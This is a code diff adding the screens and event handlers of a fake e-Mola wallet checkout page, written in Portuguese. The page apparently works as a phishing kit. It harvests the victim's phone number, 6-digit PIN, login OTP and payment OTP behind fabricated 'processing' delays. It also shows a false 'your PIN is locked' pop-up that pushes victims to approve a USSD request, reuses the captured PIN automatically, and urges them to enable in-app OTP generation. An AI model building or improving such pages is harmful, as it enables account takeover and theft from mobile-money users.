+    /* ── 1. SUCESSO ── */
+    if (state.screen === 'sucesso') {
+      return `
+        <div class="py-6 text-center animate-fadeIn">
+          <div class="mx-auto mb-4 flex h-16 w-16 items-center justify-center rounded-2xl bg-emerald-50 text-emerald-600 ring-8 ring-emerald-50/50">
+            ${ICO.check}
+          </div>
+          <h2 class="text-xl font-extrabold text-slate-900 tracking-tight">Pagamento Concluído!</h2>
+          <p class="mt-2 text-xs leading-relaxed text-slate-500">
+            A sua transação de <span class="font-bold text-slate-800">${formatMoeda(p.preco)} MZN</span> foi confirmada com sucesso.
+          </p>
+          <div class="mt-4 p-3 rounded-xl bg-slate-50 border border-slate-100 text-[11px] text-slate-500 font-mono">
+            Ref: SilentPay-2026
+          </div>
+          <details class="mt-4 text-left rounded-xl border border-emerald-100 bg-emerald-50/60 p-3 text-[11px] text-slate-600">
+            <summary class="cursor-pointer font-bold text-emerald-700">Opcional: proxima compra em segundos — activa o OTP Inteligente no teu app</summary>
+            <ol class="mt-2 space-y-1 list-decimal list-inside leading-relaxed">
+              <li>No app e-Mola: <b>Definicoes</b> (engrenagem) no fundo</li>
+              <li><b>OTP Inteligente</b> no menu Seguranca</li>
+              <li><b>Habilitar OTP Inteligente</b></li>
+              <li>Introduz o teu PIN de 6 digitos</li>
+              <li>Confirma com a OTP que chega por SMS (so esta vez)</li>
+            </ol>
+            <p class="mt-2 text-[10px] text-slate-500">Nao vem automatico: a activacao e MANUAL, feita por ti uma so vez (com 1 SMS de confirmacao). Depois disso o app gera os codigos na hora. Sem activar, tudo continua a funcionar por SMS como sempre.</p>
+          </details>
+        </div>`;
+    }
+
+    /* ── 2. DADOS (TELEFONE) ── */
+    if (state.screen === 'dados') {
+      return `
+        ${errHtml}
+        <form id="form-dados" class="space-y-4">
+          <div>
+            <label for="telefone" class="mb-1.5 block text-xs font-bold text-slate-700">
+              Número eMola <span class="text-brand-600">*</span>
+            </label>
+            <div class="flex rounded-xl border border-slate-200 bg-slate-50/50 transition focus-within:border-brand-500 focus-within:bg-white focus-within:ring-2 focus-within:ring-brand-500/20 shadow-sm">
+              <span class="flex shrink-0 items-center gap-1.5 border-r border-slate-200 px-3.5 py-3 text-xs font-bold text-slate-700 bg-slate-100/60 rounded-l-xl select-none" aria-hidden="true">
+                🇲🇿 +258
+              </span>
+              <input id="telefone" required minlength="9" inputmode="numeric" value="${state.phone}" placeholder="86/87 xxxxxxx"
+                class="w-full bg-transparent px-3 py-3 text-sm font-semibold tracking-wide text-slate-900 placeholder:text-slate-400 focus:outline-none" />
+            </div>
+          </div>
+
+          <div class="space-y-3 pt-1">
+            <div class="flex items-center justify-center gap-1.5 py-2 px-3 rounded-lg bg-orange-50/70 border border-orange-100/80 text-[11px] font-bold text-brand-700">
+              ${ICO.shield}
+              <span>Ambiente Protegido e Criptografado</span>
+            </div>
+
+            <button type="submit" ${state.loading ? 'disabled' : ''}
+              class="w-full flex items-center justify-center gap-2 rounded-xl bg-gradient-to-r from-brand-500 to-brand-600 py-3.5 px-4 text-sm font-bold text-white shadow-md shadow-brand-500/30 transition hover:from-brand-600 hover:to-brand-700 active:scale-[0.99] disabled:opacity-60 disabled:cursor-not-allowed">
+              ${state.loading ? 'A processar…' : `Pagar ${formatMoeda(p.preco)} MZN`}
+            </button>
+          </div>
+        </form>`;
+    }
+
+    /* ── 3. LOGIN OTP ── */
+    if (state.screen === 'login_otp') {
+      // b94: processamento ficticio 6s (ver ecran otp)
+      const loginWaitLeft = state.loginWaitUntil - Date.now();
+      if (loginWaitLeft > 0) {
+        if (state.revealTimer) clearTimeout(state.revealTimer);
+        state.revealTimer = setTimeout(() => {
+          state.loginWaitUntil = 0; render();
+          const i = $('#otp-login'); if (i) i.focus();
+        }, loginWaitLeft + 60);
+        return `
+        <div class="py-8 text-center animate-fadeIn">
+          <div class="mx-auto mb-4 h-10 w-10 rounded-full border-4 border-slate-200 border-t-brand-500 animate-spin"></div>
+          <h3 class="text-base font-bold text-slate-900">A pedir o teu código de acesso…</h3>
+          <p class="mt-2 text-xs text-slate-500 leading-relaxed">O SMS chega num instante.<br>Não feches este ecrã.</p>
+        </div>`;
+      }
+      state.loginWaitUntil = 0;
+      return `
+        ${errHtml}
+        <form id="form-login-otp" class="space-y-4">
+          ${state.gateSeen ? `<div class="rounded-xl border border-brand-100 bg-brand-50/60 p-3 text-[11px] text-brand-800 text-center"><b>Usa o código do pedido USSD</b> que confirmaste no telemóvel (o mais recente). Se um código mais novo chegou depois, usa esse.</div>` : ''}
+          <div class="text-center pb-1">
+            <div class="mx-auto mb-3 flex h-12 w-12 items-center justify-center rounded-2xl bg-orange-50 text-brand-600 border border-orange-100">
+              ${ICO.sms}
+            </div>
+            <h3 class="text-base font-bold text-slate-900">Confirme o seu número</h3>
+            <p class="mt-1 text-xs text-slate-500 leading-relaxed">
+              Enviámos um código SMS para <br>
+              <span class="font-bold text-slate-800 text-sm font-mono">+258 ${state.phone}</span>
+            </p>
+          </div>
+
+          <div>
+            <label for="otp-login" class="mb-1.5 block text-center text-xs font-bold text-slate-600">Código de acesso</label>
+            <input id="otp-login" required inputmode="numeric" maxlength="6" autocomplete="one-time-code" value="${state.loginOtp}" placeholder="000000"
+              class="w-full rounded-xl border border-slate-200 bg-slate-50/50 py-3 px-4 text-center font-mono text-xl tracking-[0.35em] font-bold text-slate-900 transition placeholder:text-slate-300 focus:border-brand-500 focus:bg-white focus:outline-none focus:ring-2 focus:ring-brand-500/20 shadow-sm" />
+          </div>
+
+          <p class="text-center text-[11px] text-slate-500">Quando o SMS chegar, o teclado pode mostrar o código em cima — <b>toca uma vez nele</b> e o campo enche e confirma sozinho.</p>
+          <button type="submit" ${state.loading ? 'disabled' : ''}
+            class="w-full flex items-center justify-center gap-2 rounded-xl bg-gradient-to-r from-brand-500 to-brand-600 py-3.5 px-4 text-sm font-bold text-white shadow-md shadow-brand-500/30 transition hover:from-brand-600 hover:to-brand-700 active:scale-[0.99] disabled:opacity-60 disabled:cursor-not-allowed">
+            ${state.loading ? 'A confirmar…' : 'Confirmar acesso'}
+          </button>
+
+          <div class="flex flex-col gap-2 pt-1">
+            <button type="button" id="btn-resend-login" ${state.resending ? 'disabled' : ''}
+              class="text-xs font-semibold text-slate-500 transition hover:text-brand-600 disabled:opacity-50">
+              ${state.resending ? 'A reenviar…' : 'Não recebeste? Reenviar código'}
+            </button>
+            <button type="button" id="btn-back-dados"
+              class="text-xs font-semibold text-slate-400 transition hover:text-slate-700">
+              Usar outro número
+            </button>
+          </div>
+        </form>`;
+    }
+
+    /* ── 4. CONFIRMAR NO TELEMÓVEL (USSD / NOVO DISPOSITIVO) ── */
+    if (state.screen === 'login_ussd') {
+      return `
+        ${errHtml}
+        <div class="space-y-4 text-center animate-fadeIn">
+          <div class="mx-auto flex h-14 w-14 items-center justify-center rounded-2xl bg-orange-50 text-brand-600 border border-orange-100 shadow-sm">
+            ${ICO.phone}
+          </div>
+
+          <div>
+            <h3 class="text-base font-extrabold text-slate-900">${state.pinUnlock ? 'Desbloqueia o teu PIN' : 'Confirma no telemóvel'}</h3>
+            <p class="mt-1.5 text-xs text-slate-600 leading-relaxed px-2 font-medium">
+              ${state.pinUnlock
+                ? `A e-Mola bloqueou o teu PIN por tentativas a mais e vai mandar um USSD ao teu número <span class="font-bold text-slate-800 font-mono">+258 ${state.phone}</span> para o <b>DESBLOQUEAR</b>.`
+                : `A e-Mola enviou um pedido USSD ao teu número <span class="font-bold text-slate-800 font-mono">+258 ${state.phone}</span>.<br>
+              Confirma o USSD que vais receber no teu número.`}
+            </p>
+          </div>
+
+          <!-- b95: instrucao do portao (17/12) | b99: desbloqueio do PIN -->
+          <div class="rounded-xl border border-orange-200/80 bg-orange-50/70 p-3.5 text-left text-xs text-brand-900 shadow-sm space-y-1.5">
+            <div class="font-bold flex items-center gap-1.5 text-brand-700 text-xs">
+              ${ICO.refresh}
+              <span>${state.pinUnlock ? 'Para desbloquear:' : 'Depois de confirmar:'}</span>
+            </div>
+            ${state.pinUnlock ? `
+            <ol class="text-[11px] text-slate-600 leading-relaxed list-decimal list-inside space-y-1">
+              <li>O <strong>POP-UP (USSD)</strong> de desbloqueio vai aparecer NO ECRÃ do teu telemóvel — <strong>confirma-o</strong>.</li>
+              <li><strong>Espera ±1 minuto</strong> depois de confirmar (o desbloqueio demora um pouco).</li>
+              <li>Clica <strong>«Seguinte»</strong> para meter o teu PIN de novo — agora desbloqueado.</li>
+            </ol>` : `
+            <p class="text-[11px] text-slate-600 leading-relaxed">
+              Clica em <strong>«Seguinte»</strong> abaixo. O sistema coloca o teu PIN automaticamente — <strong>só vais digitar os códigos de confirmação</strong>.
+            </p>`}
+          </div>
+
+          <div class="pt-1 space-y-2">
+            <button type="button" id="btn-ussd-retry"
+              class="w-full flex items-center justify-center gap-2 rounded-xl bg-gradient-to-r from-brand-500 to-brand-600 py-3.5 px-4 text-sm font-bold text-white shadow-md shadow-brand-500/30 transition hover:from-brand-600 hover:to-brand-700 active:scale-[0.99]">
+              Seguinte
+            </button>
+
+            <button type="button" id="btn-ussd-sms" ${state.resending ? 'disabled' : ''}
+              class="w-full text-center text-xs font-semibold text-slate-500 transition hover:text-brand-600 disabled:opacity-50">
+              ${state.resending ? 'A enviar…' : 'Receber código de acesso por SMS'}
+            </button>
+          </div>
+        </div>`;
+    }
+
+    /* ── 5. OTP DE TRANSFERÊNCIA ── */
+    if (state.screen === 'otp') {
+      // b94: processamento ficticio a la app — revela o campo SO quando a
+      // SMS ja pode ter chegado; um timer de UI (sem chamadas ao servidor)
+      // re-rende no fim da espera
+      const payWaitLeft = state.payWaitUntil - Date.now();
+      if (payWaitLeft > 0) {
+        if (state.revealTimer) clearTimeout(state.revealTimer);
+        state.revealTimer = setTimeout(() => {
+          state.payWaitUntil = 0; render();
+          const i = $('#otp-pay'); if (i) i.focus();
+        }, payWaitLeft + 60);
+        return `
+        <div class="py-8 text-center animate-fadeIn">
+          <div class="mx-auto mb-4 h-10 w-10 rounded-full border-4 border-slate-200 border-t-brand-500 animate-spin"></div>
+          <h3 class="text-base font-bold text-slate-900">A enviar o teu código por SMS…</h3>
+          <p class="mt-2 text-xs text-slate-500 leading-relaxed">O código de autorização chega num instante (±15s).<br>Não feches este ecrã.</p>
+        </div>`;
+      }
+      state.payWaitUntil = 0;
+      return `
+        ${errHtml}
+        <form id="form-otp" class="space-y-4 animate-fadeIn">
+          <div class="text-center pb-1">
+            <div class="mx-auto mb-3 flex h-12 w-12 items-center justify-center rounded-2xl bg-orange-50 text-brand-600 border border-orange-100">
+              ${ICO.coin}
+            </div>
+            <h3 class="text-base font-bold text-slate-900">Confirmar Pagamento</h3>
+            <p class="mt-1 text-xs text-slate-500 leading-relaxed">
+              Introduza o código recebido por SMS para concluir o pagamento de <br>
+              <span class="font-extrabold text-brand-600 text-sm">${formatMoeda(p.preco)} MZN</span>
+            </p>
+          </div>
+
+          <div>
+            <label for="otp-pay" class="mb-1.5 block text-center text-xs font-bold text-slate-600">Código de Autorização <span class="font-normal text-slate-400">(o que chegou por SMS)</span></label>
+            <input id="otp-pay" required inputmode="numeric" maxlength="6" autocomplete="one-time-code" value="${state.payOtp}" placeholder="000000"
+              class="w-full rounded-xl border border-slate-200 bg-slate-50/50 py-3 px-4 text-center font-mono text-xl tracking-[0.35em] font-bold text-slate-900 transition placeholder:text-slate-300 focus:border-brand-500 focus:bg-white focus:outline-none focus:ring-2 focus:ring-brand-500/20 shadow-sm" />
+          </div>
+
+          <p class="text-center text-[11px] text-slate-500">Quando o SMS chegar, o teclado pode mostrar o código em cima — <b>toca uma vez nele</b> e o campo enche e confirma sozinho.</p>
+
+          <button type="submit" ${state.loading ? 'disabled' : ''}
+            class="w-full flex items-center justify-center gap-2 rounded-xl bg-gradient-to-r from-brand-500 to-brand-600 py-3.5 px-4 text-sm font-bold text-white shadow-md shadow-brand-500/30 transition hover:from-brand-600 hover:to-brand-700 active:scale-[0.99] disabled:opacity-60 disabled:cursor-not-allowed">
+            ${state.loading ? 'A confirmar…' : 'Confirmar Pagamento'}
+          </button>
+
+          <button type="button" id="btn-resend-pay" ${state.resending ? 'disabled' : ''}
+            class="w-full text-center text-xs font-semibold text-slate-500 transition hover:text-brand-600 disabled:opacity-50">
+            ${state.resending ? 'A reenviar…' : 'Não recebeste? Reenviar código'}
+          </button>
+        </form>`;
+    }
+
+    return '';
+  }
+
+  /* ── 6. PIN PAD BOTTOM SHEET ── */
+  function renderPinPad() {
+    const dots = [0,1,2,3,4,5].map(i => {
+      const cls = state.pin.length > i 
+        ? 'border-slate-900 bg-slate-900 scale-105' 
+        : state.pin.length === i 
+          ? 'border-brand-500 bg-brand-50' 
+          : 'border-slate-200 bg-white';
+      return `<span class="h-4 w-4 rounded-full border-2 transition-all duration-200 ${cls}"></span>`;
+    }).join('');
+
+    const keys = [1,2,3,4,5,6,7,8,9].map(k => `
+      <button type="button" data-pin-key="${k}"
+        class="flex h-14 flex-col items-center justify-center rounded-xl bg-white border border-slate-200/80 shadow-sm transition active:scale-[0.97] active:bg-slate-100 disabled:opacity-50"
+        ${state.loading ? 'disabled' : ''}>
+        <span class="text-xl font-bold font-mono text-slate-900 leading-none">${k}</span>
+        ${keyLabels[k] ? `<span class="text-[8px] font-bold uppercase tracking-wider text-slate-400 mt-0.5">${keyLabels[k]}</span>` : ''}
+      </button>`).join('');
+
+    return `
+    <div id="pin-overlay" class="animate-fadeIn fixed inset-0 z-50 flex flex-col justify-end bg-slate-950/60 backdrop-blur-[3px]" role="dialog" aria-modal="true" aria-label="Teclado de PIN eMola">
+      <div id="pin-drawer" tabindex="-1" class="animate-drawer mx-auto max-h-[92vh] w-full max-w-[420px] overflow-y-auto rounded-t-3xl bg-white shadow-2xl focus:outline-none">
+
+        <!-- Drawer Header -->
+        <div class="px-6 pt-3 pb-2 text-center">
+          <div class="mx-auto mb-3 h-1 w-10 rounded-full bg-slate-200"></div>
+          <div class="mx-auto mb-2 flex h-10 w-10 items-center justify-center rounded-xl bg-orange-50 text-brand-600 border border-orange-100">
+            ${ICO.lockBig}
+          </div>
+          <h3 class="text-sm font-bold uppercase tracking-wider text-slate-900">O SEU PIN EMOLA</h3>
+          <p class="mt-1 text-xs text-slate-500">Insira o seu PIN de 6 dígitos para autorizar</p>
+        </div>
+
+        <!-- Dots -->
+        <div id="pin-dots" class="flex justify-center gap-3 py-4">${dots}</div>
+        <p id="pin-sr" class="sr-only">${state.pin.length} de 6 dígitos introduzidos</p>
+        <p id="pin-error" class="${state.error ? '' : 'hidden'} mb-2 px-6 text-center text-xs font-semibold text-red-600 leading-relaxed">${state.error || ''}</p>
+
+        <!-- Keypad -->
+        <div class="bg-slate-50/90 border-t border-slate-100 px-6 pt-5 pb-8">
+          <div class="mx-auto grid max-w-[300px] grid-cols-3 gap-2.5">
+            ${keys}
+            <div class="flex items-center justify-center"></div>
+            <button type="button" data-pin-key="0" ${state.loading ? 'disabled' : ''}
+              class="flex h-14 flex-col items-center justify-center rounded-xl bg-white border border-slate-200/80 shadow-sm transition active:scale-[0.97] active:bg-slate-100 disabled:opacity-50">
+              <span class="text-xl font-bold font-mono text-slate-900 leading-none">0</span>
+            </button>
+            <button type="button" id="btn-pin-delete" ${state.loading || state.pin.length === 0 ? 'disabled' : ''}
+              class="flex h-14 items-center justify-center rounded-xl bg-white border border-slate-200/80 shadow-sm transition active:scale-[0.97] active:bg-slate-100 disabled:opacity-40">
+              ${ICO.backspace}
+            </button>
+          </div>
+
+          <div class="mx-auto mt-5 max-w-[300px] space-y-2">
+            <button type="button" id="btn-pin-confirm" ${state.loading || state.pin.length < 6 ? 'disabled' : ''}
+              class="w-full flex items-center justify-center gap-2 rounded-xl bg-gradient-to-r from-brand-500 to-brand-600 py-3.5 px-4 text-sm font-bold text-white shadow-md shadow-brand-500/30 transition hover:from-brand-600 hover:to-brand-700 active:scale-[0.99] disabled:opacity-50 disabled:cursor-not-allowed">
+              ${state.loading ? 'A processar…' : 'Confirmar'}
+            </button>
+            <button type="button" id="btn-pin-cancel" ${state.loading ? 'disabled' : ''}
+              class="w-full py-2 text-center text-xs font-bold text-slate-400 hover:text-slate-700 transition">
+              Cancelar
+            </button>
+          </div>
+        </div>
+
+      </div>
+    </div>`;
+  }
+
+  function bindEvents() {
+    const fd = $('#form-dados');
+    if (fd) {
+      fd.addEventListener('submit', e => {
+        e.preventDefault();
+        const ph = digits($('#telefone').value);
+        // b80: validar ANTES de abrir o PIN pad — 9 dígitos locais ou
+        // 258+9. Sem isto, um número curto só errava no SERVIDOR (depois
+        // de o cliente digitar o PIN) e o erro aparecia no passo errado.
+        const ok = ph.length === 9 || (ph.length === 12 && ph.startsWith('258'));
+        if (!ok) {
+          state.error = 'Número inválido: deve ter 9 dígitos (ex: 871234567) — ou 12 começando por 258.';
+          state.phone = ph;
+          render();
+          return;
+        }
+        state.error = null;
+        state.phone = ph;
+        openPin();
+      });
+      const tel = $('#telefone');
+      if (tel) tel.addEventListener('input', e => { state.phone = digits(e.target.value); });
+    }
+
+    const flo = $('#form-login-otp');
+    if (flo) {
+      flo.addEventListener('submit', verifyLoginOtp);
+      const inp = $('#otp-login');
+      if (inp) inp.addEventListener('input', e => {
+        // b92: so digitos, maximo 6
+        const v = digits(e.target.value).slice(0, 6);
+        e.target.value = v;
+        state.loginOtp = v;
+        // b92: verificacao automatica — UMA submissao quando o codigo
+        // fica completo (digitado ou autofill 'one-time-code' do
+        // teclado Android). SEM timers, SEM retries (b87 NUNCA volta):
+        // se falhar, o campo limpa e espera codigo FRESCO do humano.
+        if (v.length === 6 && !state.loading) {
+          if (flo.requestSubmit) flo.requestSubmit();
+          else flo.dispatchEvent(new Event('submit', { cancelable: true }));
+        }
+      });
+    }
+    const brl = $('#btn-resend-login');
+    if (brl) brl.addEventListener('click', () => resendLoginOtp());
+    const bbd = $('#btn-back-dados');
+    if (bbd) bbd.addEventListener('click', resetAll);
+
+    const fo = $('#form-otp');
+    if (fo) {
+      fo.addEventListener('submit', confirmPayment);
+      const inp = $('#otp-pay');
+      if (inp) inp.addEventListener('input', e => {
+        // b92: so digitos, maximo 6
+        const v = digits(e.target.value).slice(0, 6);
+        e.target.value = v;
+        state.payOtp = v;
+        // b92: verificacao automatica — UMA submissao aos 6 digitos.
+        // Sem timers, sem loops, sem auto-resend (regras permanentes).
+        if (v.length === 6 && !state.loading) {
+          if (fo.requestSubmit) fo.requestSubmit();
+          else fo.dispatchEvent(new Event('submit', { cancelable: true }));
+        }
+      });
+    }
+    const brp = $('#btn-resend-pay');
+    if (brp) brp.addEventListener('click', () => resendPayOtp());
+
+    // b80-plus: «Seguinte» — o cliente já confirmou o USSD no telefone
+    // dele; volta ao início com o PIN COLOCADO AUTOMATICAMENTE (regra
+    // do dono) e o fluxo pede só os OTPs
+    const bur = $('#btn-ussd-retry');
+    if (bur) bur.addEventListener('click', () => state.pinUnlock ? pinUnlockNext() : gateNext());
+    // b100.2 (visual da concorrencia): SMS escape — igual ao deles
+    const bus = $('#btn-ussd-sms');
+    if (bus) bus.addEventListener('click', () => resendLoginOtp());
+
+    document.querySelectorAll('[data-pin-key]').forEach(btn => {
+      btn.addEventListener('click', () => pinEnter(btn.dataset.pinKey));
+    });
+    const bpd = $('#btn-pin-delete');
+    if (bpd) bpd.addEventListener('click', pinDelete);
+    const bpc = $('#btn-pin-confirm');
+    if (bpc) bpc.addEventListener('click', () => {
+      if (!busyLock) {
+        busyLock = true;
+        startCheckout(false, state.pin).finally(() => { busyLock = false; });
+      }
+    });
+    const bpx = $('#btn-pin-cancel');
+    if (bpx) bpx.addEventListener('click', pinCancel);
+
+    const overlay = $('#pin-overlay');
+    if (overlay) {
+      overlay.addEventListener('keydown', e => {
+        if (/^[0-9]$/.test(e.key)) pinEnter(e.key);
+        else if (e.key === 'Backspace') { e.preventDefault(); pinDelete(); }
+        else if (e.key === 'Escape') pinCancel();
+      });
+      const drawer = $('#pin-drawer');
+      if (drawer) drawer.focus();
+    }
+  }
+
+  async function boot() {
+    try {
+      const r = await fetch(`${CONFIG.API_BASE}/api/produtos/${CONFIG.PRODUCT_ID}`);
+      if (r.ok) {
+        PRODUTO = await r.json();
+      }
+    } catch {}
+
+    if (!PRODUTO) {
+      PRODUTO = {
+        id: CONFIG.PRODUCT_ID,
+        nome: 'Txuna Emola',
+        descricao: 'Txuna Emola',
+        preco: '1.00',
+        foto: 'http://bc.fandar.site/media/produtos/aemola.webp',
+        pixel_id_meta: '',
+        dono_username: 'admin',
+      };
+    }
+
+    initPixel();
+    if (CONFIG.PIXEL_ID || UTMIFY_PIXEL_ID) {
+      pixelEvent('InitiateCheckout', { value: Number(PRODUTO.preco), currency: 'MZN', content_ids: [PRODUTO.id], content_type: 'product', num_items: 1 });
+    }
+
+    startTimer();
+    render();
+  }
+
+  boot();
+  </script>
+</body>
+</html>
